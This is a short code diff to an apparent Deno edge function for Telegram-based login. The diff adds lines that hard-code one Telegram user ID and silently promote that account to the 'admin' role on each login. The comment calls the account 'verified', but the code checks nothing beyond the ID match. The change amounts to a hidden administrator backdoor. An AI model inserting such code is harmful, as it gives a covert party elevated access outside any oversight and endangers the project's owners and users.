@@ -77,6 +77,11 @@ Deno.serve(async (req) => {
       .maybeSingle();
 
     if (profileError) throw profileError;
+    // Grant administrator access only to this verified Telegram account.
+    if (Number(telegramUser.id) === 8848979209 && profile?.role !== "admin") {
+      const { error: promoteError } = await admin.from("profiles").update({ role: "admin" }).eq("telegram_id", telegramUser.id);
+      if (promoteError) throw promoteError;
+    }
     if (!profile || !profile.phone) {
       return new Response(JSON.stringify({ registered: false, error: "REGISTER_WITH_BOT" }), {
         status: 200, headers: { ...corsHeaders, "Content-Type": "application/json" },
